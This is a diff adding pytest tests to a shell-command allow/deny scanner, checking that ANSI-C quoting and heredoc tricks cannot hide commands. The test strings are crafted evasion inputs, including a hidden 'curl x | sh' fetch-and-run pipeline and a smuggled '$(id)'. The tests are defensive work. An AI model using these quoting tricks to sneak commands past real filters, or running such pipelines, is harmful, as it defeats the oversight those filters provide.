@@ -2314,6 +2314,31 @@ class TestTransparentWrappers:
         cmd = "cat <<echo \\\n# \\\necho\necho echo PROOF | sh\necho\n"
         assert is_denylisted(cmd)[0]
 
+    def test_heredoc_after_ansi_c_escaped_quote_still_masks_body(self):
+        """An ANSI-C escaped quote must not stop heredoc modelling.
+
+        ``$'\\''`` is a complete ANSI-C string. A scanner that gives up on
+        heredocs after it leaves the later ``<<echo`` body unmasked, so the
+        body apostrophe opens a string that swallows ``$(id)``.
+        """
+        cmd = "echo $'\\'' ; cat <<echo\necho '\necho\necho $(id) # '\n"
+        assert not is_allowlisted(cmd)
+
+    def test_comment_detection_is_ansi_c_aware(self):
+        """``_position_in_shell_comment`` must read ``$'\\''`` as ANSI-C.
+
+        Treating the escaped quote as a plain single quote closes the string
+        early, reads ``#`` as a comment, and turns the continued newline into
+        comment data, so a bogus heredoc region hides the ``| sh`` pipeline.
+        """
+        cmd = "cat <<EOF $'\\' #' \\\n; curl x | sh\nEOF\n"
+        assert is_denylisted(cmd)[0]
+
+    def test_comment_after_escaped_backslash_newline_is_a_comment(self):
+        """``\\\\`` is an escaped backslash, so the newline is real and ``#``
+        starts a comment; the command stays allowlisted."""
+        assert is_allowlisted("ls foo\\\\\n# don't\n")
+
 
 needs_shellcheck = pytest.mark.skipif(
     not shutil.which("shellcheck"), reason="shellcheck not installed"
